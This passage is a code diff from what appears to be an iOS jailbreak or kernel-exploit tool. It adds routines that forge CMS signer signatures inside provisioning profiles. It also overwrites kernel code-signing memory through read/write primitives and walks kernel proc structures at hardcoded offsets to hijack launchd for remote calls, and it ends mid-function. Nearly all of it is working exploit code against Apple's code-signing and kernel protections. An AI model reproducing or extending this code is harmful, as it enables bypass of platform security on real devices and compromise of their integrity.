@@ -436,6 +436,270 @@ static NSData *KPXTBlob(const uint8_t *p, size_t n) {
     return [NSData dataWithBytes:p length:n];
 }
 
+static const uint8_t kXTP256OrderN[32] = {
+    0xff,0xff,0xff,0xff,0x00,0x00,0x00,0x00,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,
+    0xbc,0xe6,0xfa,0xad,0xa7,0x17,0x9e,0x84,0xf3,0xb9,0xca,0xc2,0xfc,0x63,0x25,0x51
+};
+
+static int KPXTBE32Cmp(const uint8_t a[32], const uint8_t b[32]) {
+    for (int i = 0; i < 32; i++) {
+        if (a[i] < b[i]) return -1;
+        if (a[i] > b[i]) return 1;
+    }
+    return 0;
+}
+
+static void KPXTBE32Sub(uint8_t a[32], const uint8_t b[32]) {
+    uint16_t borrow = 0;
+    for (int i = 31; i >= 0; i--) {
+        int diff = (int)a[i] - (int)b[i] - (int)borrow;
+        if (diff < 0) {
+            diff += 256;
+            borrow = 1;
+        } else {
+            borrow = 0;
+        }
+        a[i] = (uint8_t)diff;
+    }
+}
+
+static void KPXTDigestModP256N(const uint8_t *digest, size_t dlen, uint8_t out32[32]) {
+    memset(out32, 0, 32);
+    for (size_t i = 0; i < dlen; i++) {
+        uint8_t byte = digest[i];
+        for (int bit = 7; bit >= 0; bit--) {
+            uint8_t carry = 0;
+            for (int j = 31; j >= 0; j--) {
+                uint16_t v = ((uint16_t)out32[j] << 1) | carry;
+                carry = (uint8_t)(v >> 8);
+                out32[j] = (uint8_t)(v & 0xff);
+            }
+            out32[31] |= (uint8_t)((byte >> bit) & 1);
+            if (carry || KPXTBE32Cmp(out32, kXTP256OrderN) >= 0) {
+                KPXTBE32Sub(out32, kXTP256OrderN);
+            }
+        }
+    }
+    BOOL allZero = YES;
+    for (int i = 0; i < 32; i++) {
+        if (out32[i] != 0) { allZero = NO; break; }
+    }
+    if (allZero) out32[31] = 1;
+}
+
+static NSData *KPXTDerMakeBigInt(const uint8_t *be, size_t len) {
+    size_t i = 0;
+    while (i + 1 < len && be[i] == 0) i++;
+    NSMutableData *body = [NSMutableData data];
+    if (be[i] & 0x80) {
+        uint8_t z = 0;
+        [body appendBytes:&z length:1];
+    }
+    [body appendBytes:be + i length:len - i];
+    return KPDerMakeTLV(0x02, (const uint8_t *)body.bytes, body.length);
+}
+
+static BOOL KPXTExtractIssuerAndSerial(NSData *cert, NSData **outIssuer, NSData **outSerial) {
+    const uint8_t *b = (const uint8_t *)cert.bytes;
+    size_t total = cert.length;
+    KPDerSpan cRoot;
+    if (!KPDerReadSpan(b, total, 0, &cRoot) || cRoot.tag != 0x30) return NO;
+    NSMutableArray<NSValue *> *cCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, cRoot.contentOff, cRoot.contentLen, cCh) || cCh.count < 3) return NO;
+    NSRange tbsR = [cCh[0] rangeValue];
+    KPDerSpan tbs;
+    if (!KPDerReadSpan(b, total, tbsR.location, &tbs) || tbs.tag != 0x30) return NO;
+    NSMutableArray<NSValue *> *tCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, tbs.contentOff, tbs.contentLen, tCh) || tCh.count < 5) return NO;
+    KPDerSpan serSp, issSp;
+    NSRange r0 = [tCh[0] rangeValue];
+    KPDerSpan sp0;
+    if (!KPDerReadSpan(b, total, r0.location, &sp0)) return NO;
+    NSUInteger idxSerial = (sp0.tag == 0xa0) ? 1 : 0;
+    if (idxSerial + 2 >= tCh.count) return NO;
+    NSRange sr = [tCh[idxSerial] rangeValue];
+    NSRange ir = [tCh[idxSerial + 2] rangeValue];
+    if (!KPDerReadSpan(b, total, sr.location, &serSp) || serSp.tag != 0x02) return NO;
+    if (!KPDerReadSpan(b, total, ir.location, &issSp) || issSp.tag != 0x30) return NO;
+    if (outSerial) *outSerial = [NSData dataWithBytes:b + serSp.tlvOff length:serSp.tlvLen];
+    if (outIssuer) *outIssuer = [NSData dataWithBytes:b + issSp.tlvOff length:issSp.tlvLen];
+    return YES;
+}
+
+static NSData *KPXTBuildCMSWithSignerECDSA(NSData *origCMS, NSArray<NSData *> *certList,
+                                           NSData *signerCert, BOOL isTrig) {
+    NSData *issuerTLV = nil, *serialTLV = nil;
+    if (!KPXTExtractIssuerAndSerial(signerCert, &issuerTLV, &serialTLV)) return nil;
+
+    const uint8_t *b = (const uint8_t *)origCMS.bytes;
+    size_t total = origCMS.length;
+    KPDerSpan root, sd;
+    if (!KPXTFindSignedDataSpan(origCMS, &root, &sd)) return nil;
+    NSMutableArray<NSValue *> *sdCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, sd.contentOff, sd.contentLen, sdCh)) return nil;
+
+    // Extract eContent and locate SignerInfos (last SET 0x31 in SignedData).
+    NSData *eContent = nil;
+    NSInteger signerInfosIdx = -1;
+    for (NSUInteger i = 0; i < sdCh.count; i++) {
+        NSRange r = [sdCh[i] rangeValue];
+        KPDerSpan sp;
+        if (!KPDerReadSpan(b, total, r.location, &sp)) return nil;
+        if (sp.tag == 0x30 && !eContent) {
+            NSMutableArray<NSValue *> *eciCh = [NSMutableArray array];
+            if (KPCollectChildSpans(b, total, sp.contentOff, sp.contentLen, eciCh)) {
+                for (NSValue *ev in eciCh) {
+                    NSRange er = ev.rangeValue;
+                    KPDerSpan esp, oct;
+                    if (KPDerReadSpan(b, total, er.location, &esp) && esp.tag == 0xa0 &&
+                        KPDerReadSpan(b, total, esp.contentOff, &oct) && oct.tag == 0x04) {
+                        eContent = [NSData dataWithBytes:b + oct.contentOff length:oct.contentLen];
+                    }
+                }
+            }
+        } else if (sp.tag == 0x31) {
+            signerInfosIdx = (NSInteger)i;
+        }
+    }
+    if (signerInfosIdx < 0) return nil;
+
+    NSRange sisR = [sdCh[(NSUInteger)signerInfosIdx] rangeValue];
+    KPDerSpan sisSp;
+    if (!KPDerReadSpan(b, total, sisR.location, &sisSp)) return nil;
+    NSMutableArray<NSValue *> *sisCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, sisSp.contentOff, sisSp.contentLen, sisCh) || sisCh.count < 1) return nil;
+    NSRange siR = [sisCh[0] rangeValue];
+    KPDerSpan siSp;
+    if (!KPDerReadSpan(b, total, siR.location, &siSp) || siSp.tag != 0x30) return nil;
+    NSMutableArray<NSValue *> *siCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, siSp.contentOff, siSp.contentLen, siCh) || siCh.count < 5) return nil;
+
+    NSRange digR = [siCh[2] rangeValue];
+    KPDerSpan digSp;
+    if (!KPDerReadSpan(b, total, digR.location, &digSp) || digSp.tag != 0x30) return nil;
+    NSMutableArray<NSValue *> *digCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, digSp.contentOff, digSp.contentLen, digCh) || digCh.count < 1) return nil;
+    KPDerSpan digOid;
+    if (!KPDerReadSpan(b, total, [digCh[0] rangeValue].location, &digOid) || digOid.tag != 0x06) return nil;
+
+    NSData *signedAttrsOrig = nil;
+    NSData *toHash = eContent;
+    NSRange r3 = [siCh[3] rangeValue];
+    KPDerSpan sp3;
+    if (!KPDerReadSpan(b, total, r3.location, &sp3)) return nil;
+    if (sp3.tag == 0xa0) {
+        signedAttrsOrig = [NSData dataWithBytes:b + sp3.tlvOff length:sp3.tlvLen];
+        toHash = KPDerMakeTLV(0x31, b + sp3.contentOff, sp3.contentLen);
+    }
+    if (!toHash.length) return nil;
+
+    static const uint8_t kOidSha1[]   = { 0x2b, 0x0e, 0x03, 0x02, 0x1a };
+    static const uint8_t kOidSha256[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x01 };
+    static const uint8_t kOidSha384[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x02 };
+    static const uint8_t kOidSha512[] = { 0x60, 0x86, 0x48, 0x01, 0x65, 0x03, 0x04, 0x02, 0x03 };
+
+    uint8_t digestBuf[64] = {0};
+    size_t digestLen = 0;
+    const uint8_t *oidPtr = b + digOid.contentOff;
+    if (digOid.contentLen == sizeof(kOidSha1) && memcmp(oidPtr, kOidSha1, sizeof(kOidSha1)) == 0) {
+        CC_SHA1(toHash.bytes, (CC_LONG)toHash.length, digestBuf);
+        digestLen = CC_SHA1_DIGEST_LENGTH;
+    } else if (digOid.contentLen == sizeof(kOidSha256) && memcmp(oidPtr, kOidSha256, sizeof(kOidSha256)) == 0) {
+        CC_SHA256(toHash.bytes, (CC_LONG)toHash.length, digestBuf);
+        digestLen = CC_SHA256_DIGEST_LENGTH;
+    } else if (digOid.contentLen == sizeof(kOidSha384) && memcmp(oidPtr, kOidSha384, sizeof(kOidSha384)) == 0) {
+        CC_SHA384(toHash.bytes, (CC_LONG)toHash.length, digestBuf);
+        digestLen = CC_SHA384_DIGEST_LENGTH;
+    } else if (digOid.contentLen == sizeof(kOidSha512) && memcmp(oidPtr, kOidSha512, sizeof(kOidSha512)) == 0) {
+        CC_SHA512(toHash.bytes, (CC_LONG)toHash.length, digestBuf);
+        digestLen = CC_SHA512_DIGEST_LENGTH;
+    } else {
+        return nil;
+    }
+
+    NSData *sigSeq = nil;
+    if (isTrig) {
+        uint8_t eBytes[32];
+        KPXTDigestModP256N(digestBuf, digestLen, eBytes);
+        NSData *intE = KPXTDerMakeBigInt(eBytes, 32);
+        NSMutableData *rs = [NSMutableData dataWithData:intE];
+        [rs appendData:intE];
+        sigSeq = KPDerMakeTLV(0x30, (const uint8_t *)rs.bytes, rs.length);
+    } else {
+        uint8_t oneByte = 1;
+        NSData *intOne = KPDerMakeTLV(0x02, &oneByte, 1);
+        NSMutableData *rs = [NSMutableData dataWithData:intOne];
+        [rs appendData:intOne];
+        sigSeq = KPDerMakeTLV(0x30, (const uint8_t *)rs.bytes, rs.length);
+    }
+    NSData *sigOctet = KPDerMakeTLV(0x04, (const uint8_t *)sigSeq.bytes, sigSeq.length);
+
+    // CMS SignerInfo.signatureAlgorithm: SEQUENCE { OID ecPublicKey (1.2.840.10045.2.1) }
+    static const uint8_t kEcPubAlgSeq[] = { 0x30, 0x09, 0x06, 0x07, 0x2a, 0x86, 0x48, 0xce, 0x3d, 0x02, 0x01 };
+    static const uint8_t kVer1[] = { 0x02, 0x01, 0x01 };
+
+    NSMutableData *sidBody = [NSMutableData dataWithData:issuerTLV];
+    [sidBody appendData:serialTLV];
+    NSData *newSID = KPDerMakeTLV(0x30, (const uint8_t *)sidBody.bytes, sidBody.length);
+
+    NSMutableData *siBody = [NSMutableData data];
+    [siBody appendBytes:kVer1 length:sizeof(kVer1)];
+    [siBody appendData:newSID];
+    [siBody appendBytes:b + digR.location length:digR.length];
+    if (signedAttrsOrig) [siBody appendData:signedAttrsOrig];
+    [siBody appendBytes:kEcPubAlgSeq length:sizeof(kEcPubAlgSeq)];
+    [siBody appendData:sigOctet];
+
+    NSData *newSI = KPDerMakeTLV(0x30, (const uint8_t *)siBody.bytes, siBody.length);
+    NSData *newSignerInfos = KPDerMakeTLV(0x31, (const uint8_t *)newSI.bytes, newSI.length);
+
+    NSMutableData *certsBody = [NSMutableData data];
+    for (NSData *c in certList) {
+        if (c.length < 8 || ((const uint8_t *)c.bytes)[0] != 0x30) return nil;
+        KPDerSpan cs;
+        if (!KPDerReadSpan((const uint8_t *)c.bytes, c.length, 0, &cs) || cs.tlvLen != c.length) return nil;
+        [certsBody appendData:c];
+    }
+    NSData *certsA0 = KPDerMakeTLV(0xa0, (const uint8_t *)certsBody.bytes, certsBody.length);
+
+    NSMutableData *sdBody = [NSMutableData data];
+    BOOL replacedCerts = NO;
+    for (NSUInteger i = 0; i < sdCh.count; i++) {
+        NSRange r = [sdCh[i] rangeValue];
+        KPDerSpan sp;
+        if (!KPDerReadSpan(b, total, r.location, &sp)) return nil;
+        if (sp.tag == 0xa0 && !replacedCerts) {
+            [sdBody appendData:certsA0];
+            replacedCerts = YES;
+        } else if ((NSInteger)i == signerInfosIdx) {
+            [sdBody appendData:newSignerInfos];
+        } else {
+            [sdBody appendBytes:b + r.location length:r.length];
+        }
+    }
+    if (!replacedCerts) return nil;
+    NSData *newSD = KPDerMakeTLV(0x30, (const uint8_t *)sdBody.bytes, sdBody.length);
+    NSData *newA0 = KPDerMakeTLV(0xa0, (const uint8_t *)newSD.bytes, newSD.length);
+
+    NSMutableArray<NSValue *> *rootCh = [NSMutableArray array];
+    if (!KPCollectChildSpans(b, total, root.contentOff, root.contentLen, rootCh)) return nil;
+    NSMutableData *ciBody = [NSMutableData data];
+    BOOL ciReplaced = NO;
+    for (NSValue *v in rootCh) {
+        NSRange r = v.rangeValue;
+        KPDerSpan sp;
+        if (!KPDerReadSpan(b, total, r.location, &sp)) return nil;
+        if (sp.tag == 0xa0 && !ciReplaced) {
+            [ciBody appendData:newA0];
+            ciReplaced = YES;
+        } else {
+            [ciBody appendBytes:b + r.location length:r.length];
+        }
+    }
+    if (!ciReplaced) [ciBody appendData:newA0];
+    return KPDerMakeTLV(0x30, (const uint8_t *)ciBody.bytes, ciBody.length);
+}
+
 #pragma mark launchd RemoteCall file & process helpers
 
 typedef struct {
@@ -694,7 +958,7 @@ static uint8_t KPXTHexNibble(uint8_t c) {
     return 0;
 }
 
-static int KPXTMaskMatchingDedupNodes(uint64_t slide, NSString *uuid, uint64_t *addrs, uint64_t *origVals, int maxItems) {
+static int KPXTMaskMatchingDedupNodes(uint64_t slide, NSString *uuid, uint64_t *addrs, uint64_t *origVals, int maxItems, BOOL useObservedWrite) {
     if (maxItems <= 0) return 0;
     uint8_t candA[16] = {0};
     BOOL hasA = NO;
@@ -738,7 +1002,8 @@ static int KPXTMaskMatchingDedupNodes(uint64_t slide, NSString *uuid, uint64_t *
         uint64_t q0 = 0;
         if (krw_kreadbuf(node, &q0, 8) != KRWStatusOK) continue;
         uint64_t nv0 = q0 ^ UINT64_C(0xffffffffffffffff);
-        if (krw_kwrite64_exact(node, nv0) == KRWStatusOK) {
+        int wst = useObservedWrite ? krw_kwrite64_observed(node, nv0) : krw_kwrite64_exact(node, nv0);
+        if (wst == KRWStatusOK) {
             uint64_t rb = 0;
             krw_kreadbuf(node, &rb, 8);
             if (rb == nv0) {
@@ -769,10 +1034,11 @@ static BOOL KPXTWriteSmallSync(NSString *path, NSData *data) {
 
 #pragma mark Single-thread sequential TXM test executor (v2 — no concurrent KRW, no daemon kills, no stack writes)
 
-static NSUInteger KPXTRestoreMaskedNodes(const uint64_t *addrs, const uint64_t *origVals, int count) {
+static NSUInteger KPXTRestoreMaskedNodes(const uint64_t *addrs, const uint64_t *origVals, int count, BOOL useObservedWrite) {
     NSUInteger ok = 0;
     for (int i = 0; i < count; i++) {
-        if (krw_kwrite64_exact(addrs[i], origVals[i]) == KRWStatusOK) {
+        int wst = useObservedWrite ? krw_kwrite64_observed(addrs[i], origVals[i]) : krw_kwrite64_exact(addrs[i], origVals[i]);
+        if (wst == KRWStatusOK) {
             uint64_t rb = 0;
             if (krw_kreadbuf(addrs[i], &rb, 8) == KRWStatusOK && rb == origVals[i]) ok++;
         }
@@ -968,285 +1234,329 @@ static NSUInteger KPXTRestoreMaskedNodes(const uint64_t *addrs, const uint64_t *
             }];
         }
     }
+    for (int siMode = 0; siMode < 2; siMode++) {
+        BOOL keepGenuine = (siMode == 0);
+        for (int pass = 0; pass < 2; pass++) {
+            BOOL isTrig = (pass == 1);
+            NSData *signerCert = isTrig ? cSTrig : cSSafe;
+            NSMutableArray<NSData *> *full = [NSMutableArray array];
+            [full addObject:signerCert];
+            if (keepGenuine) [full addObjectsFromArray:genuineCerts];
+            NSData *cms = KPXTBuildCMSWithSignerECDSA(origCMS, full, signerCert, isTrig);
+            NSUInteger cnt = cms ? KPXTCountCertsInCMS(cms) : 0;
+            NSString *label = [NSString stringWithFormat:@"si-%@-%@",
+                               keepGenuine ? @"withgen" : @"onlyec", isTrig ? @"TRIG" : @"SAFE"];
+            if (!cms || cnt != full.count) {
+                KPXTOut(report, @"DER SignerInfo self-check FAILED for %@ — skipping", label);
+                continue;
+            }
+            [runPlan addObject:@{
+                @"label": label, @"pair": @(6 + siMode), @"kind": isTrig ? @"TRIG" : @"SAFE",
+                @"trigger": @(isTrig), @"cms": cms,
+            }];
+        }
+    }
     KPXTOut(report, @"Prepared %lu DER-verified CMS runs (single-thread sequential; local mmap + local posix_spawn + sync launchd spawn).",
             (unsigned long)runPlan.count);
 
     KRWInfo info = krw_info();
     uint64_t slide = info.kernelSlide;
-    KPXTOut(report, @"KRW ready: base=0x%llx slide=0x%llx caps=0x%llx (bulk session NOT used)",
-            (unsigned long long)info.kernelBase, (unsigned long long)slide, (unsigned long long)info.capabilities);
+    int quiesceSt = krw_transport_quiesce(10000);
+    BOOL bulkActive = KPS3BeginBulkSession(report);
+    KPXTOut(report, @"KRW ready: base=0x%llx slide=0x%llx caps=0x%llx quiesce=%d bulk=%d",
+            (unsigned long long)info.kernelBase, (unsigned long long)slide,
+            (unsigned long long)info.capabilities, quiesceSt, bulkActive);
 
-    // Set up launchd session once (sequential, proven pattern from KPJailbreakSpawnModule).
-    uint64_t roStart = 0, roEnd = 0;
-    KPRead64(KP24A446ROZoneBoundsUnslid + slide, &roStart);
-    KPRead64(KP24A446ROZoneBoundsUnslid + 8 + slide, &roEnd);
-    KPRSetROZoneBounds(roStart, roEnd);
-
-    uint64_t selfProc = KPFindSelfProc24A446(slide, report);
-    uint64_t selfTask = selfProc ? (selfProc + KP24A446ProcTaskOffset) : 0;
-    uint64_t procRO = selfProc ? KPRReadKObjPtr(selfProc + KP24A446ProcROOffset) : 0;
-    uint64_t prTask = procRO ? KPRReadKObjPtr(procRO + KP24A446ProcROTaskOffset) : 0;
-    uint64_t launchdProc = KPS3FindProcByPid24A446(1, slide, report);
-    uint64_t launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
-    uint32_t lPid = 0;
-    if (launchdProc) KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
-    uint64_t lProcRO = launchdProc ? KPRReadKObjPtr(launchdProc + KP24A446ProcROOffset) : 0;
-    uint64_t lPrTask = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) : 0;
-    uint32_t csmWord = 0;
-    KPRead32(kXTUnslidCSMFlagByte + slide, &csmWord);
-    KPXTOut(report, @"proc preflight: selfProc=0x%llx selfTask=0x%llx launchdProc=0x%llx lPid=%u lPrTaskOK=%d CSMbit0=%u",
-            (unsigned long long)selfProc, (unsigned long long)selfTask, (unsigned long long)launchdProc,
-            lPid, (int)(lPrTask == launchdTask), csmWord & 1);
-    if (!launchdProc || lPid != 1 || lPrTask != launchdTask || !selfTask || prTask != selfTask) {
-        self.statusSummary = @"Process/task preflight failed";
-        KPXTOut(report, @"VERDICT: PREFLIGHT_PROC_LAYOUT_FAIL");
-        return report;
-    }
-
-    uint64_t localScrSlide = KPRLocalSharedCacheSlide();
-    uint32_t taskSharedOff = 0;
-    if (localScrSlide && localScrSlide < 0x100000000ULL) {
-        uint8_t blob[0x200];
-        if (KPRReadBuf(selfTask + 0x500, blob, sizeof(blob))) {
-            for (size_t o = 0; o + 4 <= sizeof(blob); o += 4) {
-                uint32_t v = 0;
-                memcpy(&v, blob + o, 4);
-                if (v == (uint32_t)localScrSlide) {
-                    taskSharedOff = (uint32_t)(0x500 + o);
-                    break;
-                }
-            }
-        }
-    }
-    int64_t fnAdjust = 0;
-    if (taskSharedOff && localScrSlide) {
-        uint32_t tScr = 0;
-        if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
-            tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
-            fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
-        }
-    }
-
-    BOOL lsStarted = NO;
-    KPRSession ls;
-    memset(&ls, 0, sizeof(ls));
-    uint64_t lbuf = 0;
-    int64_t ldFnAdjust = fnAdjust;
     NSString *finalVerdict = @"SEQUENTIAL_TEST_COMPLETE_NO_REBOOT";
     NSString *summaryText = @"Done";
-    NSUInteger safeCompleted = 0, trigCompleted = 0, dedupPosDeltaRuns = 0, ldSpawnOKRuns = 0;
+    NSUInteger safeCompleted = 0, trigCompleted = 0, dedupPosDeltaRuns = 0, ldSpawnOKRuns = 0, localSpawnOKRuns = 0;
+    BOOL ldAvailable = NO;
     BOOL ldBroken = NO;
 
     @try {
-        NSString *ldVerdict = nil, *ldSummary = nil;
-        NSMutableString *srep = [[NSMutableString alloc] init];
-        if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask,
-                                    srep, "txm2-ld", &ldVerdict, &ldSummary)) {
-            lsStarted = ls.active;
-            KPXTOut(report, @"launchd session start failed: %@ %@\n%@", ldVerdict, ldSummary, srep);
-            finalVerdict = @"LAUNCHD_SESSION_START_FAIL";
-            summaryText = ldSummary ?: @"launchd session start failed";
-            self.statusSummary = summaryText;
-            KPXTOut(report, @"VERDICT: %@", finalVerdict);
-            return report;
+        // Set up launchd session once (sequential, proven pattern with active bulk KRW session).
+        uint64_t roStart = 0, roEnd = 0;
+        KPRead64(KP24A446ROZoneBoundsUnslid + slide, &roStart);
+        KPRead64(KP24A446ROZoneBoundsUnslid + 8 + slide, &roEnd);
+        KPRSetROZoneBounds(roStart, roEnd);
+
+        uint64_t selfProc = KPFindSelfProc24A446(slide, report);
+        uint64_t selfTask = selfProc ? (selfProc + KP24A446ProcTaskOffset) : 0;
+        uint64_t procRO = selfProc ? KPRReadKObjPtr(selfProc + KP24A446ProcROOffset) : 0;
+        uint64_t prTask = procRO ? KPRReadKObjPtr(procRO + KP24A446ProcROTaskOffset) : 0;
+        uint64_t launchdProc = KPS3FindProcByPid24A446(1, slide, report);
+        uint64_t launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
+        uint32_t lPid = 0;
+        if (launchdProc) KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
+        uint64_t lProcRO = launchdProc ? KPRReadKObjPtr(launchdProc + KP24A446ProcROOffset) : 0;
+        uint64_t lPrTask = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) : 0;
+        uint32_t csmWord = 0;
+        KPRead32(kXTUnslidCSMFlagByte + slide, &csmWord);
+        KPXTOut(report, @"proc preflight: selfProc=0x%llx selfTask=0x%llx launchdProc=0x%llx lPid=%u lPrTaskOK=%d CSMbit0=%u",
+                (unsigned long long)selfProc, (unsigned long long)selfTask, (unsigned long long)launchdProc,
+                lPid, (int)(lPrTask == launchdTask), csmWord & 1);
+        BOOL procPreflightOK = (launchdProc && lPid == 1 && lPrTask == launchdTask && selfTask && prTask == selfTask);
+        if (!procPreflightOK) {
+            KPXTOut(report, @"WARN: Process/task preflight failed — running local mmap/posix_spawn only");
         }
-        lsStarted = YES;
-        KPXTOut(report, @"launchd session started thread=0x%llx (sequential use only)", (unsigned long long)ls.thread);
 
-        uint64_t mallocFn = KPRTargetFn(KPRFnAddr("malloc"), fnAdjust);
-        uint64_t ma[1] = { 0x10000 };
-        uint64_t lbufRaw = 0;
-        if (!KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbufRaw, srep, "txm2.malloc") ||
-            !KPRIsPlausibleUserPtr(lbufRaw)) {
-            KPXTOut(report, @"launchd malloc failed");
-            finalVerdict = @"LAUNCHD_MALLOC_FAIL";
-            summaryText = @"launchd malloc failed";
-            self.statusSummary = summaryText;
-            KPXTOut(report, @"VERDICT: %@", finalVerdict);
-            return report;
-        }
-        lbuf = lbufRaw;
-        uint64_t setjmpFn = KPRTargetFn(KPRFnAddr("setjmp"), fnAdjust);
-        if (!setjmpFn) setjmpFn = KPRTargetFn(KPRFnAddr("_setjmp"), fnAdjust);
-        uint64_t pathAddr = lbuf + 0x4000;
-
-        [[NSFileManager defaultManager] createDirectoryAtPath:rootDir withIntermediateDirectories:YES attributes:nil error:nil];
-
-        for (NSUInteger ri = 0; ri < runPlan.count; ri++) {
-            NSDictionary *item = runPlan[ri];
-            NSString *label = item[@"label"];
-            BOOL isTrig = [item[@"trigger"] boolValue];
-            NSData *cms = item[@"cms"];
-            int pairIdx = [item[@"pair"] intValue];
-
-            KPXTSetDurableStage([NSString stringWithFormat:@"prep label=%@ idx=%lu/%lu", label, (unsigned long)ri, (unsigned long)runPlan.count]);
-
-            // 1. Local file preparation in our own sandbox (no RemoteCall).
-            NSString *bDir = [rootDir stringByAppendingPathComponent:[NSString stringWithFormat:@"R%lu.app", (unsigned long)ri]];
-            [[NSFileManager defaultManager] removeItemAtPath:bDir error:nil];
-            NSError *fsErr = nil;
-            BOOL mkOK = [[NSFileManager defaultManager] createDirectoryAtPath:bDir withIntermediateDirectories:YES attributes:nil error:&fsErr];
-            NSString *execPath = [bDir stringByAppendingPathComponent:execName];
-            NSString *pPath = [bDir stringByAppendingPathComponent:@"embedded.mobileprovision"];
-            NSString *iPath = [bDir stringByAppendingPathComponent:@"Info.plist"];
-            BOOL cpOK = NO;
-            if (mkOK) {
-                cpOK = [[NSFileManager defaultManager] copyItemAtPath:srcExecPath toPath:execPath error:&fsErr];
-            }
-            BOOL wProv = [cms writeToFile:pPath options:NSDataWritingAtomic error:&fsErr];
-            BOOL wInfo = [infoData writeToFile:iPath options:NSDataWritingAtomic error:&fsErr];
-            chmod(execPath.fileSystemRepresentation, 0755);
-            chmod(pPath.fileSystemRepresentation, 0644);
-            BOOL prepOK = mkOK && cpOK && wProv && wInfo;
-            if (!prepOK) {
-                KPXTOut(report, @"[%@] LOCAL PREP FAILED mk=%d cp=%d prov=%d info=%d err=%@", label, mkOK, cpOK, wProv, wInfo, fsErr);
-                KPXTSetDurableStage([NSString stringWithFormat:@"prep_failed label=%@", label]);
-                continue;
-            }
-
-            KPXTSetDurableStage([NSString stringWithFormat:@"dedup_snap label=%@", label]);
-            NSMutableArray<NSNumber *> *nodesBefore = [NSMutableArray array];
-            NSUInteger dedupBefore = KPTXDedupListNodes(slide, nodesBefore);
-            uint64_t maskAddrs[64];
-            uint64_t maskOrigs[64];
-            int nMask = KPXTMaskMatchingDedupNodes(slide, uuidStr, maskAddrs, maskOrigs, 64);
-            KPXTOut(report, @"[%@] prep OK (provLen=%lu) dedupBefore=%lu maskedUUIDnodes=%d",
-                    label, (unsigned long)cms.length, (unsigned long)dedupBefore, nMask);
-
-            int localMmapRet = -999, localMmapErrno = 0;
-            int localSpawnRet = -999;
-            int32_t localChildExitSt = -1;
-            BOOL localChildExited = NO;
-
-            @try {
-                // 2. Local mmap PROT_EXEC (in our process; no launchd involved).
-                KPXTSetDurableStage([NSString stringWithFormat:@"local_mmap label=%@", label]);
-                int mfd = open(execPath.fileSystemRepresentation, O_RDONLY | O_CLOEXEC);
-                if (mfd >= 0) {
-                    size_t mapLen = (srcExecSize < 0x40000) ? (size_t)srcExecSize : (size_t)0x40000;
-                    void *mp = mmap(NULL, mapLen, PROT_READ | PROT_EXEC, MAP_PRIVATE, mfd, 0);
-                    if (mp != MAP_FAILED) {
-                        localMmapRet = 0;
-                        munmap(mp, mapLen);
-                    } else {
-                        localMmapRet = -1;
-                        localMmapErrno = errno;
-                    }
-                    close(mfd);
-                } else {
-                    localMmapRet = -2;
-                    localMmapErrno = errno;
-                }
-                KPXTOut(report, @"[%@] local mmap(PROT_EXEC): ret=%d errno=%d", label, localMmapRet, localMmapErrno);
-
-                // Sequential read-only KRW dedup snapshot (nothing running in background).
-                KPXTSetDurableStage([NSString stringWithFormat:@"dedup_after_mmap label=%@", label]);
-                NSUInteger dedupAfterMmap = KPTXDedupListNodes(slide, nil);
-                KPXTOut(report, @"[%@] dedup after local mmap = %lu (delta=%ld)", label,
-                        (unsigned long)dedupAfterMmap, (long)((long)dedupAfterMmap - (long)dedupBefore));
-
-                // 3. Local posix_spawn (may be sandbox-denied -> log ret code).
-                KPXTSetDurableStage([NSString stringWithFormat:@"local_spawn label=%@", label]);
-                pid_t cpid = 0;
-                char * const argvLocal[2] = { (char *)execPath.fileSystemRepresentation, NULL };
-                localSpawnRet = posix_spawn(&cpid, execPath.fileSystemRepresentation, NULL, NULL, argvLocal, NULL);
-                if (localSpawnRet == 0 && cpid > 0) {
-                    for (int w = 0; w < 20; w++) {
-                        int st = 0;
-                        pid_t wp = waitpid(cpid, &st, WNOHANG);
-                        if (wp == cpid) {
-                            localChildExited = YES;
-                            localChildExitSt = st;
+        uint64_t localScrSlide = KPRLocalSharedCacheSlide();
+        uint32_t taskSharedOff = 0;
+        if (procPreflightOK && localScrSlide && localScrSlide < 0x100000000ULL) {
+            uint32_t fastScr = 0;
+            if (KPRRead32(selfTask + 0x644, &fastScr) && fastScr == (uint32_t)localScrSlide) {
+                taskSharedOff = 0x644;
+            } else {
+                uint8_t blob[0x200];
+                if (KPRReadBuf(selfTask + 0x500, blob, sizeof(blob))) {
+                    for (size_t o = 0; o + 4 <= sizeof(blob); o += 4) {
+                        uint32_t v = 0;
+                        memcpy(&v, blob + o, 4);
+                        if (v == (uint32_t)localScrSlide) {
+                            taskSharedOff = (uint32_t)(0x500 + o);
                             break;
                         }
-                        usleep(20000);
-                    }
-                    if (!localChildExited) {
-                        kill(cpid, SIGKILL);
-                        int st2 = 0;
-                        waitpid(cpid, &st2, 0);
-                        localChildExitSt = st2;
                     }
                 }
-                KPXTOut(report, @"[%@] local posix_spawn: ret=%d childPid=%d exited=%d st=0x%x",
-                        label, localSpawnRet, (int)cpid, localChildExited, (unsigned int)(localChildExitSt & 0xffff));
+            }
+        }
+        int64_t fnAdjust = 0;
+        if (procPreflightOK && taskSharedOff && localScrSlide) {
+            uint32_t tScr = 0;
+            if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
+                tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
